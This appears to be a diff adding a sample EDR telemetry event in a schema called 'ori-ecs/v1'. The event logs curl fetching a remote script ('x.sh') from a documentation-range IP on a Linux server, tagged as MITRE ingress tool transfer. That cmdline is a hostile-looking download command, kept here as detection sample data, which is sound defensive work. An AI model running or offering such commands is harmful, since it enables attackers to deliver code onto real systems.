@@ -1,0 +1,31 @@
+{
+  "schema": "ori-ecs/v1",
+  "event_id": "01JGF3K7V9WQ2M8N4P6R0T2X5Y",
+  "ts": "2026-12-27T14:03:11.482Z",
+  "ts_ingest": "2026-12-27T14:03:11.503Z",
+  "tenant_id": "tnt_9f2c",
+  "host_id": "host_7f31a0",
+  "agent_version": "1.0.0",
+  "policy_version": 14,
+  "seq": 918273,
+  "category": "edr",
+  "module": "edr.process",
+  "source": "local_proc",
+  "action": "process_start",
+  "severity": 4,
+  "outcome": "success",
+  "host": {"name": "srv-app-01", "os": "linux", "os_version": "24.04", "ip": ["10.0.4.12"]},
+  "user": {"name": "svc_deploy", "uid": 1001, "domain": null},
+  "process": {
+    "pid": 4821, "ppid": 1, "name": "curl",
+    "cmdline": "curl -fsSL http://198.51.100.9/x.sh",
+    "exe": "/usr/bin/curl", "sha256": null,
+    "parent_name": "bash"
+  },
+  "file": {"path": null, "sha256": null, "size": null},
+  "network": {"src_ip": null, "dest_ip": "198.51.100.9", "dest_port": 80, "proto": "tcp"},
+  "mitre": {"tactic": "TA0011", "technique": "T1105"},
+  "raw": {"ref": "blob:queue/…", "truncated": false, "bytes": 0},
+  "labels": {"collector": "edr", "batch": "0"},
+  "correlation": null
+}
